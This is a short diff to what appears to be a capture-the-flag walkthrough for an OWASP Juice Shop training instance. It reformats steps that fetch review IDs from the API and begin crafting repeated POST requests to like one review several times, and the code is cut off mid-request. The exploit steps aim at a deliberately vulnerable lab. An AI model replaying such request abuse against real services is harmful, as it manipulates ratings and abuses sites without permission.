@@ -4,11 +4,13 @@
 1. Navigate to any product page with reviews at `/#/search`
 2. Open browser console (F12)
 3. Get a review ID from the reviews displayed on the product page:
- - `fetch('https://ctf.juice.cyber.epitest.eu/rest/products/1/reviews')
-  .then(r => r.json())
-  .then(d => console.log(d.data[0]._id))`
-4. Craft multiple POST requests to like the same review:
+ ```javascript
+ fetch('https://ctf.juice.cyber.epitest.eu/rest/products/1/reviews')
+    .then(r => r.json())
+    .then(d => console.log(d.data[0]._id))
 ```
+4. Craft multiple POST requests to like the same review:
+```javascript
   const reviewId = 'uanAWfA8HMzFWLy7b'
 
 fetch('https://ctf.juice.cyber.epitest.eu/rest/products/reviews', {
